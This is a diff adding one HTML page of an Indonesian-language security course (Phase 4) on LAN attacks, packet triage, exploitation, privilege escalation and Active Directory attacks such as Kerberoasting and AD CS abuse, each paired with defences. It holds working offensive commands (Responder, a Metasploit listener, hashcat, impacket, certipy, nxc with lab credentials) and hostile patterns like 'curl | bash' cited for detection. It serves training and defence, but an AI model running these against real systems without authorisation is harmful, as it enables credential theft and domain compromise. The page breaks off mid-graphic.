@@ -1,0 +1,1428 @@
+<section class="cs p4" id="cssec4">
+<div class="fase-intro" id="csfi4">
+  <div class="sh">
+    <div class="sbadge">04</div>
+    <div>
+      <div class="stitle">Fase 4 — Jaringan Internal, Eksploitasi &amp; Active Directory</div>
+      <div class="sdesc">Begitu seorang penyerang memperoleh satu pijakan awal di dalam jaringan perusahaan, perimeter luar tidak lagi cukup. Fase ini membedah serangan LAN dan analisis paket (Wireshark/tcpdump), eksploitasi terverifikasi serta eskalasi hak Linux/Windows, graf serangan Active Directory &amp; Hybrid Entra ID, hingga teknik pivoting dan pertahanan micro-segmentation.</div>
+      <div class="smeta">
+        <span class="mc">4 Modul (4.1–4.4)</span>
+        <span class="mc">Red Team + Blue Team</span>
+        <span class="mc">Lab &amp; RoE Only</span>
+        <span class="mc">Prerequisite: Fase 3</span>
+      </div>
+    </div>
+  </div>
+  <div class="snav">
+    <a class="snavi" href="#cs4a">4.1 Network Attacks &amp; Wireshark</a>
+    <a class="snavi" href="#cs4b">4.2 Exploitation &amp; PrivEsc</a>
+    <a class="snavi" href="#cs4c">4.3 Active Directory &amp; Kerberos</a>
+    <a class="snavi" href="#cs4d">4.4 Pivoting &amp; Micro-Segmentation</a>
+  </div>
+  <div class="topic-nav">
+    <div class="topic-nav-info">
+      <div class="topic-nav-counter">4 topik · Fase 04</div>
+      <div class="topic-nav-title">Mulai dari: 4.1 Network Attacks, Wireshark &amp; tcpdump</div>
+    </div>
+    <div class="topic-nav-btns">
+      <button class="tnbtn" onclick="goToPage('csfi3')">← Fase 3</button>
+      <button class="tnbtn primary" onclick="goTo(18)">Mulai Fase 4 →</button>
+    </div>
+  </div>
+</div><!-- /csfi4 -->
+
+<!-- =========================================================================
+     4.1 NETWORK ATTACKS, WIRESHARK & TCPDUMP
+     ========================================================================= -->
+<div class="sub" id="cs4a">
+  <div class="subtit"><span class="ac">4.1</span> Network Attacks, Wireshark &amp; tcpdump <span class="subid">// serangan LAN, MitM &amp; forensik paket</span></div>
+
+  <div class="prose">
+    <p>Banyak organisasi menginvestasikan firewall mahal di gerbang internet, tetapi di dalam <strong>LAN kantor</strong> masih membiarkan protokol broadcast lama — <code>ARP</code>, <code>LLMNR</code>, <code>NBT-NS</code>, dan <code>mDNS</code> — aktif tanpa verifikasi identitas. Analoginya seperti <strong>berteriak di ruang terbuka</strong>: ketika laptop karyawan di subnet <code>10.10.20.0/24</code> bertanya <em>&ldquo;Di mana server file print-srv?&rdquo;</em>, penyerang di meja sebelah cukup menjawab duluan <em>&ldquo;Saya servernya — kirim hash login kamu ke sini!&rdquo;</em></p>
+    <p>Modul ini menyandingkan dua sisi sekaligus: cara penyerang menyalahgunakan protokol LAN lokal serta cara <strong>Blue Team / SOC Analyst</strong> membedah bukti <code>.pcap</code> dengan <strong>Wireshark</strong> dan <strong>tcpdump</strong> secara cepat sebelum insiden melebar ke Active Directory.</p>
+
+    <h4>Peta Serangan LAN &amp; Mitigasi Switch Enterprise</h4>
+  </div>
+
+  <div style="overflow-x:auto">
+    <table class="rt">
+      <thead>
+        <tr>
+          <th>Serangan</th>
+          <th>Mekanisme &amp; Dampak Risiko</th>
+          <th>Mitigasi Switch / GPO (Blue)</th>
+          <th>Indikator Deteksi</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td>ARP Spoofing</td>
+          <td>Memalsukan pemetaan IP&ndash;MAC (<em>Bettercap</em>) sehingga trafik korban ke gateway melewati laptop penyerang (MitM).</td>
+          <td>Aktifkan <strong>DAI</strong> (Dynamic ARP Inspection) + Port Security + 802.1X di switch akses.</td>
+          <td>1 MAC mengklaim banyak IP atau MAC gateway berubah mendadak.</td>
+        </tr>
+        <tr>
+          <td>Rogue DHCP</td>
+          <td>Server DHCP liar membagikan IP, gateway, dan DNS palsu ke VLAN untuk membajak trafik internal.</td>
+          <td>Aktifkan <strong>DHCP Snooping</strong> (hanya port uplink server DHCP resmi yang <em>trusted</em>).</td>
+          <td>DHCP Offer muncul dari port workstation non-server.</td>
+        </tr>
+        <tr>
+          <td>LLMNR / NBT-NS</td>
+          <td>Meracuni resolusi nama broadcast (<em>Responder</em>) saat DNS gagal agar korban mengirim hash <strong>NTLMv2</strong>.</td>
+          <td>Matikan <strong>LLMNR</strong> via GPO &amp; nonaktifkan <strong>NetBIOS over TCP/IP</strong> (DHCP opt <code>0x2</code>).</td>
+          <td>1 host menjawab ratusan query LLMNR/NBT-NS berbeda.</td>
+        </tr>
+        <tr>
+          <td>mitm6 (IPv6)</td>
+          <td>Menyamar sebagai DHCPv6 server palsu di jaringan yang mengaktifkan IPv6 tanpa pengelolaan (WPAD hijack).</td>
+          <td>Aktifkan <strong>RA Guard</strong> / DHCPv6 Guard, atau matikan IPv6 jika belum digunakan.</td>
+          <td>Rogue Router Advertisement (RA) atau DHCPv6 dari host klien.</td>
+        </tr>
+        <tr>
+          <td>NTLM Relay</td>
+          <td>Meneruskan hash/autentikasi yang tertangkap langsung ke server SMB/LDAP lain tanpa perlu di-crack.</td>
+          <td>Wajibkan <strong>SMB Signing</strong>, <strong>LDAP Signing</strong>, serta <strong>Channel Binding (EPA)</strong> via GPO.</td>
+          <td>Koneksi SMB <code>445</code> antar-workstation atau auth relay tidak wajar.</td>
+        </tr>
+        <tr>
+          <td>Cleartext Sniff</td>
+          <td>Menyadap kredensial polos dari protokol tanpa enkripsi (HTTP, FTP, Telnet, SNMPv1/v2).</td>
+          <td>Migrasi wajib ke <strong>HTTPS/TLS</strong>, SSH, SFTP, dan SNMPv3.</td>
+          <td>Payload <code>POST</code> HTTP berisi parameter password tanpa TLS.</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="cmp">
+    <div class="cmpc bad">
+      <div class="cmph">✕ LAN Tanpa Hardening (Rentan)</div>
+      <div class="cmpb"><pre>LLMNR &amp; NetBIOS  : AKTIF di semua klien
+SMB Signing      : Not Required (opsional)
+LDAP Signing     : Negotiate (bisa downgrade)
+Switch L2 Access : Tanpa DAI / DHCP Snooping
+Protokol Internal: HTTP &amp; FTP masih dipakai
+
+Dampak: 1 salah ketik hostname memicu
+pencurian hash NTLMv2 &amp; relay ke server!</pre></div>
+    </div>
+    <div class="cmpc good">
+      <div class="cmph">✓ Hardening GPO &amp; Switch Enterprise</div>
+      <div class="cmpb"><pre>GPO DNS Client   : Turn off multicast = Enabled
+DHCP Option 0x2  : Disable NetBIOS over TCP/IP
+GPO SMB &amp; LDAP   : Require Signing + EPA
+Switch Akses L2  : DAI + DHCP Snooping + 802.1X
+Protokol Internal: Wajib TLS 1.3, SSH, SNMPv3
+
+Dampak: Responder &amp; ARP/DHCP spoofing
+gagal di lapisan L2 dan L7 sekaligus.</pre></div>
+    </div>
+  </div>
+
+  <div class="prose">
+    <h4>Cheat-Sheet Filter Wireshark &amp; Perintah tcpdump / tshark</h4>
+    <p>Gunakan <strong>Display Filter</strong> di Wireshark untuk menyaring file PCAP secara interaktif, dan gunakan <strong>tcpdump / tshark</strong> ketika menganalisis langsung di server Linux tanpa GUI.</p>
+  </div>
+
+  <div style="overflow-x:auto">
+    <table class="rt">
+      <thead>
+        <tr>
+          <th>Tujuan Triase</th>
+          <th>Display Filter Wireshark</th>
+          <th>Padanan CLI (tcpdump / tshark)</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td>Filter 1 Host</td>
+          <td><code>ip.addr == 10.10.20.15</code></td>
+          <td><code>tcpdump -r cap.pcap -nn host 10.10.20.15</code></td>
+        </tr>
+        <tr>
+          <td>IP C2 Eksternal</td>
+          <td><code>ip.addr == 198.51.100.77</code></td>
+          <td><code>tcpdump -i eth0 -n host 198.51.100.77</code></td>
+        </tr>
+        <tr>
+          <td>Deteksi Port Scan</td>
+          <td><code>tcp.flags.syn == 1 &amp;&amp; tcp.flags.ack == 0</code></td>
+          <td><code>tcpdump -r cap.pcap -nn 'tcp[tcpflags] == tcp-syn'</code></td>
+        </tr>
+        <tr>
+          <td>DNS / Beacon</td>
+          <td><code>dns.qry.name contains "corp.local"</code></td>
+          <td><code>tshark -r cap.pcap -T fields -e ip.src -e dns.qry.name</code></td>
+        </tr>
+        <tr>
+          <td>HTTP Request</td>
+          <td><code>http.request.method == "POST"</code></td>
+          <td><code>tshark -r cap.pcap -Y "http.request" -T fields -e ip.dst -e http.request.uri</code></td>
+        </tr>
+        <tr>
+          <td>Trafik AD / SMB</td>
+          <td><code>smb2 || kerberos || ldap</code></td>
+          <td><code>tcpdump -r cap.pcap -nn 'port 445 or port 88 or port 389'</code></td>
+        </tr>
+        <tr>
+          <td>TLS SNI (C2)</td>
+          <td><code>tls.handshake.type == 1</code></td>
+          <td><code>tshark -r cap.pcap -Y "tls.handshake.type==1" -T fields -e tls.handshake.extensions_server_name</code></td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">Shell</span><span class="cf">capture_and_triage.sh</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. Tangkap trafik DNS &amp; HTTPS di interface eth0 tanpa DNS reverse lookup (-n)</span>
+<span class="fn">sudo tcpdump</span> -i eth0 -n <span class="st">"port 53 or port 443"</span> -w capture.pcap
+
+<span class="cm"># 2. Ekstrak daftar IP sumber &amp; domain DNS yang ditanyakan (cocok untuk cari DNS tunneling)</span>
+<span class="fn">tshark</span> -r capture.pcap -Y <span class="st">"dns.flags.response == 0"</span> -T fields -e ip.src -e dns.qry.name | sort | uniq -c | sort -rn | head
+
+<span class="cm"># 3. Mode pasif Responder untuk audit LAN (TANPA meracuni paket!)</span>
+<span class="fn">sudo responder</span> -I eth0 -A</pre></div>
+  </div>
+
+  <div class="callout info">
+    <span class="cico">🔎</span>
+    <div class="ctxt">
+      <strong>5 Langkah Triase PCAP Cepat (SOP SOC / DFIR)</strong>
+      (1) <em>Statistics → Protocol Hierarchy</em>: cek lonjakan protokol tak wajar seperti DNS/ICMP. (2) <em>Statistics → Conversations</em>: urutkan berdasarkan Bytes untuk mengendus eksfiltrasi data. (3) <em>File → Export Objects → HTTP/SMB</em>: ekstrak file yang diunduh (jangan pernah dijalankan di host asli!). (4) <em>Follow → TCP/HTTP Stream</em>: baca konteks perintah atau kredensial polos. (5) Cek <em>TLS SNI / JA3</em>: domain C2 tetap terbaca di ClientHello meski payload terenkripsi.
+    </div>
+  </div>
+
+  <div class="viz-wrap">
+    <div class="viz-title">Interactive Lab — Wireshark Display Filter Simulator (corp.local PCAP)</div>
+    <div class="viz-body">
+      <p style="font-size:13px;color:var(--text2);margin-bottom:12px;">Klik preset Display Filter di bawah (atau ketik ekspresi sederhana) untuk menyaring 12 paket simulasi dari VLAN kantor <code>10.10.20.0/24</code>. Klik salah satu baris paket untuk membedah header dan temuan Blue Team.</p>
+      <div class="cs-ctrl-row" id="cs4a-presets">
+        <button class="cs-pill-btn active" data-filter="">All</button>
+        <button class="cs-pill-btn" data-filter="tcp.flags.syn==1">tcp.flags.syn==1</button>
+        <button class="cs-pill-btn" data-filter="dns">dns</button>
+        <button class="cs-pill-btn" data-filter="smb2">smb2</button>
+        <button class="cs-pill-btn" data-filter="http.request">http.request</button>
+        <button class="cs-pill-btn" data-filter="ip.addr==198.51.100.77">ip.addr==198.51.100.77</button>
+      </div>
+      <div style="display:flex;gap:10px;align-items:center;flex-wrap:wrap;margin-bottom:14px;">
+        <input type="text" class="cs-input" id="cs4a-filter-input" placeholder="Apply a display filter... (cth: dns, smb2, 198.51.100.77)" style="max-width:420px;flex:1 1 260px;">
+        <span class="cs-badge-blue" id="cs4a-count">12 / 12 paket</span>
+        <span class="cs-badge-red" id="cs4a-alert-count">6 mencurigakan</span>
+      </div>
+      <div style="overflow-x:auto;border:1px solid var(--border);border-radius:10px;margin-bottom:14px;">
+        <table class="rt" style="margin:0;">
+          <thead>
+            <tr>
+              <th>No.</th>
+              <th>Time</th>
+              <th>Source</th>
+              <th>Destination</th>
+              <th>Proto</th>
+              <th>Info</th>
+              <th>Status</th>
+            </tr>
+          </thead>
+          <tbody id="cs4a-tbody"></tbody>
+        </table>
+      </div>
+      <div class="cs-console" id="cs4a-detail">Klik salah satu baris paket di atas untuk membuka detail decoding &amp; catatan analisis Blue Team.</div>
+    </div>
+  </div>
+
+  <div class="callout warn">
+    <span class="cico">📡</span>
+    <div class="ctxt">
+      <strong>Deteksi Dini di Port SPAN / Mirror Switch Inti</strong>
+      Sensor Suricata atau Zeek dapat segera membunyikan alarm saat melihat: (1) satu host non-server menjawab puluhan query LLMNR/NBT-NS/ARP yang tidak pernah dimintanya, (2) trafik SMB port <code>445</code> antar-workstation karyawan (indikasi scanning atau lateral movement), dan (3) subdomain DNS berentropi tinggi dengan panjang &gt;50 karakter (indikasi DNS tunneling).
+    </div>
+  </div>
+
+  <div class="cc">
+    <h3>Ringkasan &amp; Latihan Modul 4.1</h3>
+    <p>Protokol broadcast LAN yang dibiarkan aktif mengubah kesalahan ketik hostname menjadi celah pencurian hash NTLMv2. Kombinasi GPO (matikan LLMNR/NetBIOS, wajibkan SMB/LDAP Signing) dan switch L2 (DAI + DHCP Snooping) memutus serangan di hulu.</p>
+    <ul>
+      <li><strong>Latihan 1:</strong> Pada simulator di atas, terapkan filter <code>ip.addr==198.51.100.77</code> lalu identifikasi protokol yang dipakai untuk C2 beacon dan port pemindaian apa yang terjadi.</li>
+      <li><strong>Latihan 2:</strong> Buka filter <code>dns</code> dan periksa apakah ada query dengan subdomain Base32/hex berentropi tinggi — tuliskan 1 aturan Zeek/Suricata konseptual untuk menandainya.</li>
+      <li><strong>Latihan 3:</strong> Di lab VM pribadi, jalankan <code>sudo responder -I eth0 -A</code> (mode pasif saja!) selama 2 menit untuk memantau trafik broadcast tanpa mengubah paket apa pun.</li>
+    </ul>
+  </div>
+</div><!-- /cs4a -->
+
+<!-- =========================================================================
+     4.2 EXPLOITATION, PASSWORD AUDIT & PRIVILEGE ESCALATION
+     ========================================================================= -->
+<div class="sub" id="cs4b">
+  <div class="subtit"><span class="ac">4.2</span> Exploitation, Password Audit &amp; Privilege Escalation <span class="subid">// verifikasi PoC, hashcat &amp; eskalasi hak lokal</span></div>
+
+  <div class="prose">
+    <p>Dalam pentest profesional, <strong>eksploitasi bukan soal menekan tombol sampai server tumbang</strong>, melainkan membuktikan secara terkendali bahwa sebuah kerentanan benar-benar dapat dieksploitasi tanpa mengganggu ketersediaan layanan. Setelah pijakan awal (<em>foothold</em>) sebagai user biasa tercapai, auditor menilai dua risiko besar: seberapa lemah kredensial lokal/domain (audit password offline) dan apakah salah konfigurasi sistem memungkinkan eskalasi ke <code>root</code> atau <code>SYSTEM</code>.</p>
+
+    <h4>Toolkit Eksploitasi, Audit Password &amp; Enumerasi PrivEsc</h4>
+  </div>
+
+  <div style="overflow-x:auto">
+    <table class="rt">
+      <thead>
+        <tr>
+          <th>Tool</th>
+          <th>Fungsi Utama</th>
+          <th>Flag / Mode Kunci</th>
+          <th>Kebisingan</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td>SearchSploit</td>
+          <td>Mencari exploit publik lokal dari basis data Exploit-DB secara <em>offline</em>.</td>
+          <td><code>searchsploit apache 2.4</code> / <code>-x &lt;id&gt;</code></td>
+          <td><span class="cs-badge-green">Nol</span></td>
+        </tr>
+        <tr>
+          <td>Metasploit</td>
+          <td>Framework verifikasi kerentanan, modul exploit, dan listener (<code>multi/handler</code>).</td>
+          <td><code>search</code>, <code>use</code>, <strong><code>check</code></strong> dulu!</td>
+          <td><span class="cs-badge-red">Sangat Tinggi</span></td>
+        </tr>
+        <tr>
+          <td>Hashcat</td>
+          <td>Audit kekuatan hash GPU secara offline (NTLM, Kerberoast, bcrypt).</td>
+          <td><code>-m 1000</code> (NTLM), <code>-m 13100</code> (TGS)</td>
+          <td><span class="cs-badge-green">Nol (Offline)</span></td>
+        </tr>
+        <tr>
+          <td>John</td>
+          <td><em>John the Ripper</em> untuk audit arsip ZIP/PDF, KeePass, dan passphrase SSH key.</td>
+          <td><code>ssh2john id_rsa &gt; key.hash</code></td>
+          <td><span class="cs-badge-green">Nol (Offline)</span></td>
+        </tr>
+        <tr>
+          <td>Hydra</td>
+          <td>Pengujian brute-force / login online terkendali (wajib cek lockout AD!).</td>
+          <td><code>-l admin -P list -t 4</code></td>
+          <td><span class="cs-badge-red">Sangat Tinggi</span></td>
+        </tr>
+        <tr>
+          <td>LinPEAS/WinPEAS</td>
+          <td>Otomasi enumerasi jalur Privilege Escalation lokal pasca-foothold.</td>
+          <td>Audit manual dulu, lalu verifikasi temuan.</td>
+          <td><span class="cs-badge-amber">Sedang&ndash;Tinggi</span></td>
+        </tr>
+        <tr>
+          <td>GTFOBins/LOLBAS</td>
+          <td>Katalog biner sah OS yang dapat disalahgunakan untuk bypass atau eksekusi.</td>
+          <td>Referensi defensif &amp; aturan App Control.</td>
+          <td><span class="cs-badge-blue">Rendah</span></td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">Shell</span><span class="cf">responsible_verification_and_hash_audit.sh</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. Cari &amp; BACA kode exploit secara offline sebelum menguji di lab</span>
+<span class="fn">searchsploit</span> <span class="st">"tomcat 9.0"</span>
+<span class="fn">searchsploit</span> -x 48143   <span class="cm"># inspeksi baris demi baris — waspadai backdoor atau perintah DoS!</span>
+
+<span class="cm"># 2. Di Metasploit, biasakan jalankan perintah 'check' sebelum mempertimbangkan 'run'</span>
+<span class="fn">msfconsole</span> -q -x <span class="st">"use exploit/multi/handler; set LHOST 10.10.20.99; set LPORT 4444; options"</span>
+
+<span class="cm"># 3. Offline Password Audit — NTLM (-m 1000) &amp; Kerberoast TGS (-m 13100)</span>
+<span class="fn">hashcat</span> -m 1000 -a 0 hashes_ntlm.txt /usr/share/wordlists/rockyou.txt -r rules/best64.rule
+<span class="fn">hashcat</span> -m 13100 -a 0 tgs_rc4.txt /usr/share/wordlists/rockyou.txt -r rules/best64.rule
+
+<span class="cm"># 4. Uji kekuatan passphrase private SSH key milik sendiri</span>
+<span class="fn">ssh2john</span> id_rsa &gt; key.hash &amp;&amp; <span class="fn">john</span> --wordlist=rockyou.txt key.hash</pre></div>
+  </div>
+
+  <div class="callout danger">
+    <span class="cico">⚠️</span>
+    <div class="ctxt">
+      <strong>Jangan Jalankan Exploit Buta &amp; Waspadai Account Lockout!</strong>
+      Skrip PoC dari GitHub atau forum dapat menyelipkan perintah berbahaya (<code>rm -rf</code>, reverse shell asing, atau DoS yang menjatuhkan server produksi). Untuk pengujian online seperti <code>Hydra</code>, selalu konfirmasi ambang lockout AD (mis. 5&times; gagal mengunci akun 30 menit). Audit password jauh lebih aman dilakukan secara <strong>offline</strong> dari dump hash berizin RoE.
+    </div>
+  </div>
+
+  <div class="cmp">
+    <div class="cmpc bad">
+      <div class="cmph">✕ Praktik Berisiko (Asal Tembak)</div>
+      <div class="cmpb"><pre>Exploit PoC : Unduh skrip acak langsung run
+Metasploit  : Langsung exploit tanpa check
+Password    : Spray agresif → mass lockout
+Hardening   : Password 8 char tanpa MFA
+Service OS  : ImagePath tanpa tanda kutip</pre></div>
+    </div>
+    <div class="cmpc good">
+      <div class="cmph">✓ Praktik Senior (Aman &amp; Terukur)</div>
+      <div class="cmpb"><pre>Exploit PoC : Audit kode baris demi baris
+Metasploit  : Verifikasi via check di lab/RoE
+Password    : Hashcat offline + HIBP banned list
+Hardening   : Passphrase ≥14 char + FIDO2 MFA
+Service OS  : Kutip path, audit sudoers &amp; WDAC</pre></div>
+    </div>
+  </div>
+
+  <div class="viz-wrap">
+    <div class="viz-title">Interactive Lab — Linux vs Windows PrivEsc Checklist &amp; Hardening Explorer</div>
+    <div class="viz-body">
+      <p style="font-size:13px;color:var(--text2);margin-bottom:12px;">Pilih sistem operasi, lalu klik tiap temuan Privilege Escalation untuk melihat perintah deteksi, mekanisme penyalahgunaan, dan langkah remediasi Blue Team. Centang kotak <em>&ldquo;Terkoreksi&rdquo;</em> untuk memantau penurunan skor risiko host.</p>
+      <div class="cs-ctrl-row" id="cs4b-os-tabs">
+        <button class="cs-pill-btn active" data-os="linux">🐧 Linux PrivEsc (5)</button>
+        <button class="cs-pill-btn" data-os="windows">🪟 Windows PrivEsc (5)</button>
+        <span style="margin-left:auto;font-family:'IBM Plex Mono',monospace;font-size:11px;color:var(--text3);" id="cs4b-score-label">Paparan Risiko: 100% (5/5 aktif)</span>
+      </div>
+      <div class="cs-meter-track" style="margin-bottom:16px;">
+        <div class="cs-meter-fill" id="cs4b-meter" style="width:100%;background:var(--coral);"></div>
+      </div>
+      <div class="cs-split-2">
+        <div id="cs4b-list" style="display:flex;flex-direction:column;gap:8px;"></div>
+        <div style="background:var(--bg3);border:1px solid var(--border2);border-radius:10px;padding:16px;" id="cs4b-detail"></div>
+      </div>
+    </div>
+  </div>
+
+  <div class="prose">
+    <h4>Waspada LOLBins / LOLBAS: Ketika Penyerang Memakai Biner Sah OS</h4>
+    <p>Setelah masuk, penyerang modern jarang mengunggah malware berisik. Mereka memilih teknik <em>Living off the Land</em> memakai biner bawaan sistem yang sudah ditandatangani secara resmi — seperti <code>certutil.exe</code> (download &amp; decode Base64), <code>powershell.exe -enc -w hidden</code> (Event ID <code>4104</code>), <code>mshta</code>/<code>rundll32</code> dari proses parent Office, <code>vssadmin delete shadows</code> (ransomware P0!), atau <code>curl ... | bash</code> dari user web <code>www-data</code>. Pertahanan utamanya adalah <strong>WDAC / AppLocker</strong>, <strong>Sysmon Event ID 1</strong>, dan pencabutan hak eksekusi yang tak perlu.</p>
+  </div>
+
+  <div class="cc">
+    <h3>Ringkasan &amp; Latihan Modul 4.2</h3>
+    <p>Eksploitasi bertanggung jawab dimulai dari membaca kode PoC dan memakai mode verifikasi non-destruktif. Menutup celah PrivEsc lokal (SUID, <code>sudo -l</code>, cron, capabilities, Unquoted Service Path, token privileges) secara drastis membatasi dampak jika satu akun rendah berhasil dikompromikan.</p>
+    <ul>
+      <li><strong>Latihan 1:</strong> Di explorer Linux, klik temuan <code>Capabilities</code> dan jelaskan mengapa <code>cap_setuid+ep</code> pada <code>python3</code> setara memberikan shell <code>root</code>.</li>
+      <li><strong>Latihan 2:</strong> Beralih ke tab Windows, lalu centang 3 temuan yang paling sering muncul di server warisan (<em>legacy</em>) dan dokumentasikan perintah PowerShell untuk memperbaikinya.</li>
+      <li><strong>Latihan 3:</strong> Buat kebijakan password internal singkat (panjang minimum, <em>banned list</em> HIBP, dan MFA FIDO2/Passkey untuk admin/VPN) guna menetralkan dampak kebocoran hash.</li>
+    </ul>
+  </div>
+</div><!-- /cs4b -->
+
+<!-- =========================================================================
+     4.3 ACTIVE DIRECTORY, KERBEROS & IDENTITY SECURITY
+     ========================================================================= -->
+<div class="sub" id="cs4c">
+  <div class="subtit"><span class="ac">4.3</span> Active Directory, Kerberos &amp; Identity Security <span class="subid">// graf BloodHound, AD CS &amp; Tier 0 hardening</span></div>
+
+  <div class="prose">
+    <p>Mayoritas perusahaan besar bertumpu pada <strong>Active Directory (AD)</strong> sebagai pusat identitas. Kesalahan paling umum tim defender adalah fokus menambal CVE satu per satu, padahal penyerang berpikir dalam bentuk <strong>graf relasi (BloodHound CE)</strong>: merangkai izin sah — keanggotaan grup, ACL, sesi login admin, dan template sertifikat — untuk melompat dari satu akun karyawan biasa menjadi <strong>Domain Admin</strong> tanpa satu exploit kernel pun.</p>
+
+    <h4>Alur Autentikasi Kerberos (TGT vs TGS) Secara Ringkas</h4>
+    <ul>
+      <li><strong>1. AS-REQ / AS-REP (Meminta TGT):</strong> Klien membuktikan identitas ke <em>Key Distribution Center (KDC)</em> di Domain Controller menggunakan timestamp terenkripsi kunci user (<em>pre-authentication</em>). Jika pre-auth dimatikan, siapa pun bisa memanen hash untuk <strong>AS-REP Roasting</strong> (Event <code>4768</code>).</li>
+      <li><strong>2. TGS-REQ / TGS-REP (Meminta Tiket Layanan):</strong> Dengan TGT, user biasa dapat meminta tiket layanan (TGS) untuk <em>Service Principal Name (SPN)</em> mana pun di domain. Tiket ini dienkripsi memakai hash service account tersebut — jika masih memakai <strong>RC4 (<code>0x17</code>)</strong> dan password pendek, tiket dapat di-crack offline lewat <strong>Kerberoasting</strong> (Event <code>4769</code>).</li>
+      <li><strong>3. AP-REQ (Akses Server Tujuan):</strong> Klien menyerahkan TGS ke server aplikasi (mis. ERP/SQL) untuk membuktikan identitas tanpa mengirim password aslinya di jaringan.</li>
+    </ul>
+  </div>
+
+  <div style="overflow-x:auto">
+    <table class="rt">
+      <thead>
+        <tr>
+          <th>Teknik / Aset AD</th>
+          <th>Mekanisme Serangan &amp; Risiko</th>
+          <th>Tool Audit Umum</th>
+          <th>Event ID / Kontrol Kunci</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td>BloodHound CE</td>
+          <td>Memetakan relasi user, grup, ACL, sesi, dan jalur terpendek menuju Domain Admin (<em>shortest path to DA</em>).</td>
+          <td><code>bloodhound-python</code> / SharpHound</td>
+          <td>Audit rutin ACL &amp; bersihkan izin berlebih.</td>
+        </tr>
+        <tr>
+          <td>AS-REP Roasting</td>
+          <td>Meminta TGT tanpa login pada akun berstatus <em>Do not require Kerberos preauth</em>.</td>
+          <td><code>GetNPUsers.py</code> (Hashcat <code>-m 18200</code>)</td>
+          <td>Event <code>4768</code>; aktifkan preauth di semua akun!</td>
+        </tr>
+        <tr>
+          <td>Kerberoasting</td>
+          <td>Mengambil tiket TGS untuk SPN lalu memecahkan password service account secara offline.</td>
+          <td><code>GetUserSPNs.py</code> (Hashcat <code>-m 13100</code>)</td>
+          <td>Event <code>4769</code> enkripsi <code>0x17</code>; pakai <strong>gMSA + AES-256</strong>.</td>
+        </tr>
+        <tr>
+          <td>Pass-the-Hash</td>
+          <td>Mengautentikasi memakai hash NTLM atau tiket curian tanpa mengetahui plaintext password.</td>
+          <td><code>nxc</code> (NetExec) / <code>psexec.py</code></td>
+          <td><strong>Windows LAPS</strong> + grup <strong>Protected Users</strong>.</td>
+        </tr>
+        <tr>
+          <td>AD CS (ESC1/ESC8)</td>
+          <td>Template sertifikat dengan <code>ENROLLEE_SUPPLIES_SUBJECT</code> memungkinkan pemalsuan sertifikat Domain Admin!</td>
+          <td><code>Certipy</code> (<code>find</code> / <code>req</code>)</td>
+          <td>Hapus flag ESC1, aktifkan approval &amp; EPA (ESC8).</td>
+        </tr>
+        <tr>
+          <td>DCSync / NTDS</td>
+          <td>Meniru Domain Controller untuk menyalin seluruh hash domain (termasuk <code>krbtgt</code>).</td>
+          <td><code>secretsdump.py</code> (hak DA / Replication)</td>
+          <td>Event <code>4662</code> (<em>Get-Changes-All</em>) dari non-DC = P0!</td>
+        </tr>
+        <tr>
+          <td>Hybrid Entra ID</td>
+          <td>Server <strong>Entra Connect (AD Sync)</strong> di on-prem memegang hak sinkronisasi tinggi ke cloud Microsoft 365.</td>
+          <td>ROADtools / audit RBAC Entra</td>
+          <td>Klasifikasikan AD Sync &amp; AD CS sebagai <strong>Tier 0</strong>!</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">Shell</span><span class="cf">ad_authorized_audit.sh</span></div>
+    <div class="cbb"><pre><span class="cm"># Contoh audit AD terarah dengan akun uji resmi (wajib RoE, domain lab: corp.local)</span>
+<span class="fn">nxc smb</span> 10.10.30.0/24 -u budi -p <span class="st">'LabPass2026!'</span> --shares
+
+<span class="cm"># Audit apakah ada service account SPN yang rentan Kerberoasting (RC4)</span>
+<span class="fn">impacket-GetUserSPNs</span> corp.local/budi:<span class="st">'LabPass2026!'</span> -dc-ip 10.10.40.10 -request -outputfile tgs.txt
+
+<span class="cm"># Audit template sertifikat AD CS yang rentan (mis. ESC1)</span>
+<span class="fn">certipy find</span> -u budi@corp.local -p <span class="st">'LabPass2026!'</span> -dc-ip 10.10.40.10 -vulnerable -stdout</pre></div>
+  </div>
+
+  <div class="viz-wrap">
+    <div class="viz-title">Interactive Lab — BloodHound-Style AD Attack Path Graph (corp.local)</div>
+    <div class="viz-body">
+      <p style="font-size:13px;color:var(--text2);margin-bottom:12px;">Aktifkan ketiga kontrol pertahanan Blue Team di bawah ini satu per satu dan amati bagaimana setiap sisi (<em>edge</em>) menuju <strong>DC01 / Domain Admin</strong> terputus secara real-time.</p>
+      <div class="cs-ctrl-row" id="cs4c-controls">
+        <button class="cs-pill-btn" data-ctrl="gmsa" aria-pressed="false">○ gMSA + AES-256</button>
+        <button class="cs-pill-btn" data-ctrl="pu" aria-pressed="false">○ Protected Users Group</button>
+        <button class="cs-pill-btn" data-ctrl="adcs" aria-pressed="false">○ AD CS ESC1 Lock + Tiering</button>
+        <span style="margin-left:auto;" class="cs-badge-red" id="cs4c-status-badge">KRITIS · 3/3 Jalur Aktif</span>
+      </div>
+      <div class="cs-meter-track" style="margin-bottom:14px;">
+        <div class="cs-meter-fill" id="cs4c-meter" style="width:100%;background:var(--coral);"></div>
+      </div>
+
+      <svg id="cs4c-ad-svg" viewBox="0 0 820 372" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="Graf jalur serangan Active Directory gaya BloodHound" style="width:100%;max-width:820px;height:auto;display:block;margin:0 auto 14px;">
+        <rect x="6" y="6" width="808" height="360" rx="14" fill="#0d0e14" stroke="rgba(255,255,255,0.09)" stroke-width="1"/>
